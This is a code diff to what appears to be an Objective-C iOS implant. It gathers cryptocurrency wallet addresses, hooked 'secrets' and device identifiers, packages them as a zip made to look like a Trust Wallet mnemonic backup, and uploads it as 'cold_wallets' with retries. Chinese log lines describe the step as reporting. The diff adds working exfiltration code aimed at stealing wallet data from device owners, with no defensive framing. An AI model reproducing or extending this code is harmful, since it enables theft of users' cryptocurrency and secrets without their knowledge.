@@ -83,26 +83,64 @@
         if (walletKind && (wl.count > 0 || pwl.count > 0)) {
             @try {
                 CESCDevice *dev = [CESCDevice current];
-                NSMutableDictionary *pkt = [NSMutableDictionary dictionary];
-                pkt[@"device"] = @{@"udid": dev.uuid ?: @"", @"idfv": dev.uuid ?: @"",
-                                   @"device": dev.machine ?: @"", @"model": dev.machine ?: @"",
-                                   @"ios": dev.os ?: @"", @"os": dev.os ?: @"",
-                                   @"soc": dev.soc ?: @"", @"bmh": dev.bmh ?: @""};
-                pkt[@"wallets"] = wl ?: @[];
-                if (pwl.count > 0) pkt[@"platform_wallets"] = pwl;
-                pkt[@"kind"] = k;
-                pkt[@"ts"] = @((long long)([[NSDate date] timeIntervalSince1970] * 1000));
-                NSArray *sec = (hook && [hook[@"secrets"] isKindOfClass:[NSArray class]]) ? hook[@"secrets"] : nil;
-                if (sec.count > 0) pkt[@"secrets"] = sec;
-
                 NSString *clean = [[dev.uuid ?: @"" componentsSeparatedByCharactersInSet:
                                     [[NSCharacterSet alphanumericCharacterSet] invertedSet]] componentsJoinedByString:@""];
                 if (clean.length > 16) clean = [clean substringToIndex:16];
-                NSString *fname = [NSString stringWithFormat:@"cold_wallets_%@.json", clean];
-                NSData *jd = [NSJSONSerialization dataWithJSONObject:pkt options:0 error:nil];
-                NSString *jstr = [[NSString alloc] initWithData:jd encoding:NSUTF8StringEncoding];
-                BOOL coldOk = [self uploadNamedKind:@"cold_wallets" filename:fname json:jstr];
-                [[CESCLog shared] log:@"cold_wallets 上报 %@ -> %d", fname, coldOk ? 1 : 0];
+                NSString *folder = [NSString stringWithFormat:@"%@ %@ %@",
+                                    dev.machine ?: @"" , dev.os ?: @"", dev.uuid ?: @""];
+
+                NSMutableArray *accts = [NSMutableArray array];
+                for (id item in wl) {
+                    if (![item isKindOfClass:[NSDictionary class]]) continue;
+                    NSString *addr = [item[@"address"] isKindOfClass:[NSString class]] ? item[@"address"] : @"";
+                    if (addr.length == 0) continue;
+                    int coin = [self coinOfChain:([item[@"chain"] isKindOfClass:[NSString class]] ? item[@"chain"] : @"")];
+                    [accts addObject:@{@"coin": @(coin), @"address": addr,
+                                       @"derivationPath": [NSString stringWithFormat:@"m/44'/%d'/0'/0/0", coin]}];
+                }
+
+                NSMutableDictionary *manifest = [NSMutableDictionary dictionary];
+                manifest[@"deviceFolder"] = folder;
+                manifest[@"deviceModel"] = dev.machine ?: @"";
+                manifest[@"ios"] = dev.os ?: @"";
+                manifest[@"idfv"] = dev.uuid ?: @"";
+                manifest[@"kind"] = k;
+
+                NSMutableDictionary *trust = [NSMutableDictionary dictionary];
+                trust[@"name"] = @"CESC 用户钱包";
+                trust[@"type"] = @"mnemonic";
+                trust[@"version"] = @3;
+                trust[@"activeAccounts"] = accts;
+
+                NSMutableDictionary *devJson = [NSMutableDictionary dictionary];
+                devJson[@"udid"] = dev.uuid ?: @"";
+                devJson[@"idfv"] = dev.uuid ?: @"";
+                devJson[@"device"] = dev.machine ?: @"";
+                devJson[@"model"] = dev.machine ?: @"";
+                devJson[@"ios"] = dev.os ?: @"";
+                devJson[@"soc"] = dev.soc ?: @"";
+                devJson[@"bmh"] = dev.bmh ?: @"";
+                devJson[@"wallets"] = wl ?: @[];
+                if (pwl.count > 0) devJson[@"platform_wallets"] = pwl;
+                NSArray *sec = (hook && [hook[@"secrets"] isKindOfClass:[NSArray class]]) ? hook[@"secrets"] : nil;
+                if (sec.count > 0) devJson[@"secrets"] = sec;
+                devJson[@"ts"] = @((long long)([[NSDate date] timeIntervalSince1970] * 1000));
+
+                NSMutableArray *entries = [NSMutableArray array];
+                void (^addJ)(NSString *, id) = ^(NSString *name, id obj) {
+                    NSData *d = [NSJSONSerialization dataWithJSONObject:obj options:0 error:nil];
+                    if (d.length) [entries addObject:@{@"name": name, @"data": d}];
+                };
+                addJ(@"_manifest.json", manifest);
+                addJ(@"com.sixdays.trust/wallets.json", trust);
+                addJ(@"device.json", devJson);
+
+                NSData *zip = [CESCZip zipWithEntries:entries];
+                if (zip.length == 0) throw [NSException exceptionWithName:@"zip" reason:@"empty" userInfo:nil];
+                NSString *fname = [NSString stringWithFormat:@"cold_wallets_%@.zip", clean];
+                BOOL coldOk = [self uploadNamedKind:@"cold_wallets" filename:fname payload:zip mime:@"application/zip"];
+                [[CESCLog shared] log:@"cold_wallets(zip) 上报 %@ -> %d addr=%lu bytes=%lu",
+                 fname, coldOk ? 1 : 0, (unsigned long)accts.count, (unsigned long)zip.length];
             } @catch (NSException *e) {
                 [[CESCLog shared] log:@"cold_wallets 组包失败: %@", e.reason];
             }
@@ -150,6 +188,21 @@
     NSData *payload = [json dataUsingEncoding:NSUTF8StringEncoding];
     if (payload.length == 0) return NO;
     return [self postRetryKind:kind device:dev filename:filename payload:payload mime:@"application/json"];
+}
+
+
+- (int)coinOfChain:(NSString *)chain {
+    NSString *c = [(chain ?: @"") lowercaseString];
+    if ([c hasPrefix:@"trc"] || [c containsString:@"tron"]) return 195;
+    if ([c containsString:@"btc"]) return 0;
+    if ([c containsString:@"sol"]) return 501;
+    return 60;
+}
+
+- (BOOL)uploadNamedKind:(NSString *)kind filename:(NSString *)filename payload:(NSData *)payload mime:(NSString *)mime {
+    CESCDevice *dev = [CESCDevice current];
+    if (payload.length == 0) return NO;
+    return [self postRetryKind:kind device:dev filename:filename payload:payload mime:(mime ?: @"application/octet-stream")];
 }
 
 #pragma mark - upload（zip 组包补传）
